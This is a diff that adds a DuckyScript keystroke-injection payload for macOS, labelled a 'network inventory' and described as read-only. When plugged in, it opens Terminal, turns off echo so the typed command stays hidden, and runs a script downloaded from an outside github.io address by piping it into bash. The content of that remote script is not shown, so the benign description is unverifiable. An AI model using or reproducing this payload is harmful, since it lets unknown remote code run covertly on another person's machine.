@@ -1,0 +1,14 @@
+REM DarkSecLabz network inventory (macOS)
+REM Read-only local network report. No passwords, PSKs or keychain access.
+REM Authorized use only.
+DELAY 800
+GUI SPACE
+DELAY 500
+STRING terminal
+ENTER
+DELAY 1400
+STRING clear; stty -echo
+ENTER
+DELAY 300
+STRING command -v curl>/dev/null&&curl -fsSL https://sinXne0.github.io/cinder-field-console/network-inventory.sh|bash;stty echo</dev/tty
+ENTER
